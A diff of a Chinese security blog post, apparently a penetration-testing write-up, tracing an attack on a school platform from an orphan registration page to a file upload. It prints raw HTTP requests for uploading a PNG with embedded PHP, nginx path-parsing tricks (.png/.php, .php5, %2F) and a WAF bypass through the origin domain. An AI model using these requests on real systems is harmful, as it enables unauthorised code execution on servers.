@@ -6,8 +6,8 @@
   <meta http-equiv="cache-control" content="no-cache">
   <meta http-equiv="expires" content="0">
   
-  <title>从一个孤儿页面到RCE | Qexzi&#39;s Blog</title>
-  <link rel="canonical" href="https://Qexzi.github.io/2026/12/02/从一个孤儿页面到RCE/">
+  <title>从孤儿页面到RCE | Qexzi&#39;s Blog</title>
+  <link rel="canonical" href="https://Qexzi.github.io/2026/12/02/从孤儿页面到RCE/">
   <meta name="author" content="Qexzi">
   
   <meta name="description" content="网络安全学习笔记：Web 渗透、内网攻防、CTF、PWN 与计算机基础知识">
@@ -15,7 +15,7 @@
   
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
-  <meta property="og:title" content="从一个孤儿页面到RCE"/>
+  <meta property="og:title" content="从孤儿页面到RCE"/>
   <meta property="og:site_name" content="Qexzi&#39;s Blog"/>
 
   
@@ -71,7 +71,7 @@
 
   
   <!-- 结构化数据：帮助搜索引擎理解文章元信息 -->
-  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"从一个孤儿页面到RCE","datePublished":"2026-12-02T12:00:00.000Z","dateModified":"2026-12-02T12:00:00.000Z","author":{"@type":"Person","name":"Qexzi"},"mainEntityOfPage":"https://Qexzi.github.io/2026/12/02/从一个孤儿页面到RCE/","description":"前言孤儿页面+waf绕过 孤儿注册页信息收集的时候，工具丢回来一个地址： https://www.example.edu.cn/user/register 标题写的是某学校内网平台。点开一看： 这页面怎么看怎么怪。正常注册页该有的东西它一个都没有，像是被人丢在角落忘了删。 接着访问主站 https://www.example.edu.cn/，把插件全拉出来跑一遍，想看看还有没有别的可疑路径。"}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"从孤儿页面到RCE","datePublished":"2026-12-02T12:00:00.000Z","dateModified":"2026-12-02T12:00:00.000Z","author":{"@type":"Person","name":"Qexzi"},"mainEntityOfPage":"https://Qexzi.github.io/2026/12/02/从孤儿页面到RCE/","description":"前言孤儿页面+waf绕过 孤儿注册页信息收集的时候，工具丢回来一个地址： https://www.example.edu.cn/user/register 标题写的是某学校内网平台。点开一看： 这页面怎么看怎么怪。正常注册页该有的东西它一个都没有，像是被人丢在角落忘了删。 接着访问主站 https://www.example.edu.cn/，把插件全拉出来跑一遍，想看看还有没有别的可疑路径。"}</script>
   
 
 <meta name="generator" content="Hexo 8.1.1"></head>
@@ -114,7 +114,7 @@
 
 	
 		<div class="page-header">
-			<h1> 从一个孤儿页面到RCE</h1>
+			<h1> 从孤儿页面到RCE</h1>
 		</div>
 	
 
@@ -148,7 +148,7 @@
 <h1 id="孤儿注册页"><a href="#孤儿注册页" class="headerlink" title="孤儿注册页"></a>孤儿注册页</h1><p>信息收集的时候，工具丢回来一个地址：</p>
 <p><code>https://www.example.edu.cn/user/register</code></p>
 <p>标题写的是某学校内网平台。点开一看：</p>
-<p><img src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_1.png" alt="alt text"></p>
+<p><img src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_1.png" alt="alt text"></p>
 <p>这页面怎么看怎么怪。正常注册页该有的东西它一个都没有，像是被人丢在角落忘了删。</p>
 <p>接着访问主站 <code>https://www.example.edu.cn/</code>，把插件全拉出来跑一遍，想看看还有没有别的可疑路径。</p>
 <p>结果发现一个更有意思的点：<strong>所有插件，都没扫出 <code>/index/user/register</code>。</strong></p>
@@ -158,17 +158,17 @@
 <hr>
 <h1 id="注册与登录"><a href="#注册与登录" class="headerlink" title="注册与登录"></a>注册与登录</h1><p>页面既然在，那就直接注册。</p>
 <p>结果没有任何校验，连验证码都是假的，填完直接成功。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_2.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_2.png" alt="alt text"></p>
 <p>登录也顺利，返回了一个 token。</p>
 <p>顺手去浏览器里翻到的单点登录页登一下，这样能更直观地看出哪里敏感：</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_3.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_3.png" alt="alt text"></p>
 <p>点进去，跳到了校园网管理系统登录页。用刚注册的账号登——失败。插件再查路径——还是没有。</p>
 <p>三个登录页、奇怪的跳转、插件 0 结果，全都指向同一个结论：孤儿页面。</p>
 <p>那怎么办？</p>
 <p>只能靠命名习惯了。</p>
 <hr>
 <h1 id="寻找上传接口"><a href="#寻找上传接口" class="headerlink" title="寻找上传接口"></a>寻找上传接口</h1><p>于是开始猜路径。猜着猜着，<code>/index/user/profile.html</code> 出来了。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_4.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_4.png" alt="alt text"></p>
 <p>页面里躺着一个上传接口：<code>/api/ajax/upload.html</code>。</p>
 <p>有上传，就好办了。</p>
 <hr>
@@ -238,36 +238,36 @@
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">POST /api/ajax/upload.html HTTP/1.1</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">Cookie: PHPSESSID=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx; think_lang=zh-cn; f_lg=cn; uid=1001; token=00000000-0000-0000-0000-000000000000</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:158.0) Gecko/20100101 Firefox/158.0</span><br><span class="line">Accept: */*</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,zh-TW;q=0.8,zh-HK;q=0.7,en-US;q=0.6,en;q=0.5</span><br><span class="line">Accept-Encoding: gzip, deflate, br</span><br><span class="line">Connection: keep-alive</span><br><span class="line">Content-Type: multipart/form-data; boundary=abc123</span><br><span class="line">Content-Length: 149</span><br><span class="line"></span><br><span class="line">--abc123</span><br><span class="line">Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;hacker.png&quot;</span><br><span class="line">Content-Type: image/png</span><br><span class="line"></span><br><span class="line">PNG头</span><br><span class="line"></span><br><span class="line">&lt;?php echo &#x27;hacker&#x27;; ?&gt;</span><br><span class="line">--abc123--</span><br></pre></td></tr></table></figure>
 
 <p>filename 是 <code>hacker.png</code>，Content-Type 写 <code>image/png</code>，正文在 PNG 头后面跟了一句 PHP。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_5.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_5.png" alt="alt text"></p>
 <hr>
 <h1 id="直接访问"><a href="#直接访问" class="headerlink" title="直接访问"></a>直接访问</h1><p>落盘地址：<code>/uploads/&lt;日期&gt;/&lt;文件名&gt;.png</code></p>
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png HTTP/1.0</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">Cookie: PHPSESSID=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx; think_lang=zh-cn; f_lg=cn; uid=1001; token=00000000-0000-0000-0000-000000000000</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:158.0) Gecko/20100101 Firefox/158.0</span><br><span class="line">Accept: */*</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,zh-TW;q=0.8,zh-HK;q=0.7,en-US;q=0.6,en;q=0.5</span><br><span class="line">Accept-Encoding: gzip, deflate, br</span><br><span class="line">Sec-Fetch-Dest: empty</span><br><span class="line">Sec-Fetch-Mode: no-cors</span><br><span class="line">Sec-Fetch-Site: same-origin</span><br><span class="line">Priority: u=4</span><br><span class="line">Pragma: no-cache</span><br><span class="line">Cache-Control: no-cache</span><br><span class="line">Te: trailers</span><br><span class="line">Connection: keep-alive</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
 
 <p>结果：代码没有执行。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_6.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_6.png" alt="alt text"></p>
 <p>意料之中。<code>.png</code> 就是 <code>.png</code>，nginx 不会把它交给 PHP 处理。</p>
 <hr>
 <h1 id="触发-WAF"><a href="#触发-WAF" class="headerlink" title="触发 WAF"></a>触发 WAF</h1><p>按解析漏洞的套路，在文件后面补一段 <code>/.php</code>：</p>
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png/.php HTTP/1.0</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">Cookie: PHPSESSID=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx; think_lang=zh-cn; f_lg=cn; uid=1001; token=00000000-0000-0000-0000-000000000000</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:158.0) Gecko/20100101 Firefox/158.0</span><br><span class="line">Accept: */*</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,zh-TW;q=0.8,zh-HK;q=0.7,en-US;q=0.6,en;q=0.5</span><br><span class="line">Accept-Encoding: gzip, deflate, br</span><br><span class="line">Sec-Fetch-Dest: empty</span><br><span class="line">Sec-Fetch-Mode: no-cors</span><br><span class="line">Sec-Fetch-Site: same-origin</span><br><span class="line">Priority: u=4</span><br><span class="line">Pragma: no-cache</span><br><span class="line">Cache-Control: no-cache</span><br><span class="line">Te: trailers</span><br><span class="line">Connection: keep-alive</span><br></pre></td></tr></table></figure>
 
 <p>然后，防火墙来了。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_7.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_7.png" alt="alt text"></p>
 <hr>
 <h1 id="绕过-WAF"><a href="#绕过-WAF" class="headerlink" title="绕过 WAF"></a>绕过 WAF</h1><h2 id="更换请求头"><a href="#更换请求头" class="headerlink" title="更换请求头"></a>更换请求头</h2><p>第一反应是请求头的问题，改成最干净的浏览器指纹：</p>
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png/.php HTTP/1.1</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0 Safari/537.36</span><br><span class="line">Accept: */*</span><br><span class="line">Connection: close</span><br></pre></td></tr></table></figure>
 
 <p>结果：还是被拦。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_8.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_8.png" alt="alt text"></p>
 <h2 id="更换后缀"><a href="#更换后缀" class="headerlink" title="更换后缀"></a>更换后缀</h2><p>还是原域名，只把 <code>.php</code> 换成 <code>.php5</code>：</p>
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png/.php5 HTTP/1.1</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0 Safari/537.36</span><br><span class="line">Accept: */*</span><br><span class="line">Connection: close</span><br></pre></td></tr></table></figure>
 
 <p>结果：过了。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_9.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_9.png" alt="alt text"></p>
 <h2 id="编码路径"><a href="#编码路径" class="headerlink" title="编码路径"></a>编码路径</h2><p>再把路径里的 <code>/</code> 换成 <code>%2F</code>：</p>
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png%2F.php HTTP/1.1</span><br><span class="line">Host: www.example.edu.cn</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0 Safari/537.36</span><br><span class="line">Accept: */*</span><br><span class="line">Connection: close</span><br></pre></td></tr></table></figure>
 
 <p>也是成功。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_10.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_10.png" alt="alt text"></p>
 <p>三种方式打完，规律很清楚：</p>
 <table>
 <thead>
@@ -300,7 +300,7 @@
 <figure class="highlight txt"><table><tr><td class="code"><pre><span class="line">GET /uploads/&lt;日期&gt;/&lt;文件名&gt;.png/.php HTTP/1.1</span><br><span class="line">Host: www-example-edu-cn.site.waf-example.com</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0 Safari/537.36</span><br><span class="line">Accept: */*</span><br><span class="line">Connection: close</span><br></pre></td></tr></table></figure>
 
 <p>结果如下。</p>
-<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E4%B8%80%E4%B8%AA%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_11.png" alt="alt text"></p>
+<p><img loading="lazy" decoding="async" src="/images/%E4%BB%8E%E5%AD%A4%E5%84%BF%E9%A1%B5%E9%9D%A2%E5%88%B0RCE/image_11.png" alt="alt text"></p>
 <p>直接访问回源域名，就完全不用绕了。</p>
 <p>为什么？查了文章（<a target="_blank" rel="noopener" href="https://mp.weixin.qq.com/s/YGbtiLEOHSD_Kha3f67ezg%EF%BC%89%E2%80%94%E2%80%94%E6%9C%AC%E8%B4%A8%E4%B8%8A%E5%B0%B1%E6%98%AF%E6%89%BE%E5%88%B0%E5%9B%9E%E6%BA%90%E5%9F%9F%E5%90%8D%EF%BC%8C%E7%9B%B4%E6%8E%A5%E8%AE%BF%E9%97%AE%EF%BC%8C%E8%B7%B3%E8%BF%87">https://mp.weixin.qq.com/s/YGbtiLEOHSD_Kha3f67ezg）——本质上就是找到回源域名，直接访问，跳过</a> WAF 集群这一层。</p>
 <p>不过硬绕的话，WAF 集群还会检测上传文件的内容，<code>eval</code>、<code>system</code> 这类危险函数都在它的字典里。</p>
